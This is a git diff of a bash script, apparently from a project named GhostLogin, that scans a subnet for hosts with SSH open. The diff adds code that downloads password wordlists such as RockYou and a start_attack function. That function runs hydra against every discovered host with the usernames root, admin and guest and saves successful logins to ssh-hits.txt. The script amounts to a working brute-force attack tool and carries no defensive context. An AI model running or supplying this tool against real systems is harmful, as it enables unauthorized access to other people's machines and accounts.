@@ -2,10 +2,9 @@
 # Find and explore services exposed to the network and try accessing them
 
 github_url='https://raw.githubusercontent.com/agamsol/GhostLogin-Project/refs/heads/main'
-keyword_rockyou_url="${github_url}/rockyou.txt"
+keyword_rockyou_url="${github_url}/rockyou.txt.gz"
 # Future: keyword_lists_url='https://github.com/danielmiessler/SecLists/archive/master.zip'
 
-echo $keyword_rockyou_url
 # ---
 # 01 User Input and Validation
 # ✅ 1.1 Ask the user for an IP range or subnet to scan.
@@ -123,12 +122,16 @@ function bulk_scan_services {
 
     fi
 
+    >hosts.txt
+
     while IFS= read -r entry; do
 
-            echo "Host $entry has SSH Service open."
-            hosts_recorded+=("$entry")
+        echo "Host $entry has SSH Service open."
+        hosts_recorded+=("$entry")
+        echo "$entry" >>hosts.txt
 
-        done <<< "$scan_results"
+
+    done <<< "$scan_results"
 
     hosts_scan_completed=$(printf "%s, " "${hosts_recorded[@]}")
     hosts_scan_completed="${hosts_scan_completed%, }"
@@ -172,10 +175,10 @@ function select_wordlist {
     #     https://example.com/keywords.txt
     # Returns:
     #     Status code of whether the download completed
-    #     0 - Download success
-    #     1 - Download Failed
+    #     0 - Wordlist has been selected
+    #     1 - Wordlist selection canceled
 
-    default_options=("RockYou (Default)" "Custom wordlist")
+    default_options=("Short wordlist (Default)" "RockYou" "Custom wordlist")
 
     while true; do
 
@@ -202,11 +205,23 @@ function select_wordlist {
             echo "Valid selection: $selected_choice"
 
             case "$selected_choice" in
-                "RockYou (Default)")
+                "Short wordlist (Default)")
+                    if [[ ! -e "/usr/share/wordlists/short-wordlist.txt" ]]; then
+
+                        get_file "$github_url/short-wordlist.txt" '/usr/share/wordlists/short-wordlist.txt'
+
+                    fi
+                    wordlist_path='/usr/share/wordlists/short-wordlist.txt'
+
+                    logger "Wordlist selected: ${wordlist_path}"
+                    return 0
+                ;;
+
+                "RockYou")
 
                     if [[ -e "/usr/share/wordlists/rockyou.txt.gz" && ! -e "/usr/share/wordlists/rockyou.txt" ]]; then
 
-                        gunzip "/usr/share/wordlists/rockyou.txt.gz"
+                        sudo gunzip "/usr/share/wordlists/rockyou.txt.gz"
                         wordlist_path='/usr/share/wordlists/rockyou.txt'
 
                     elif [[ -e "/usr/share/wordlists/rockyou.txt" ]]; then
@@ -215,10 +230,12 @@ function select_wordlist {
 
                     else
 
-                        get_file "$keyword_rockyou_url" '/usr/share/wordlists/rockyou.txt'
+                        get_file "$keyword_rockyou_url" '/usr/share/wordlists/rockyou.txt.gz'
+                        sudo gunzip "/usr/share/wordlists/rockyou.txt.gz"
                         wordlist_path='/usr/share/wordlists/rockyou.txt'
 
                     fi
+                    logger "Wordlist selected: ${wordlist_path}"
                     return 0
                 ;;
                 "Custom wordlist")
@@ -239,6 +256,7 @@ function select_wordlist {
 
                         else
 
+                            logger "Wordlist selected: ${wordlist_path}"
                             return 0
 
                         fi
@@ -250,6 +268,7 @@ function select_wordlist {
 
         elif [[ "${selection,,}" == "" ]]; then
 
+            wordlist_path=
             return 1
 
         else
@@ -264,14 +283,33 @@ function select_wordlist {
 
 }
 
-function attempt_connections {
-    echo xd
+function start_attack {
+
+    wordlist_path=$1
+
+    usernames=("root" "admin" "guest")
+    userfile="$(mktemp)"
+
+    printf '%s\n' "${usernames[@]}" > "$userfile"
+
+    logger "Starting SSH credential attack — users: $(IFS=, ; echo "${usernames[*]}")"
+
+    hydra \
+        -L "$userfile" \
+        -P "$wordlist_path" \
+        -M 'hosts.txt' \
+        -t 4 -I -v \
+        -o ssh-hits.txt \
+        ssh
+
+    rm -f "$userfile"
+
+    return 
 }
 
 sudo -v
 logger '--init'
-ls
-select_wordlist
+
 
 while false; do
     # Ask for a valid IP and CIDR until it matches the pattern
@@ -307,8 +345,9 @@ while false; do
 done
 
 
-
-#tool_chosen=$(decide_worker $ip_range)
-# echo $tool_chosenss
+# tool_chosen=$(decide_worker $ip_range)
+echo $tool_chosen
 # bulk_scan_services $tool_chosen
+select_wordlist
 
+start_attack "$wordlist_path"
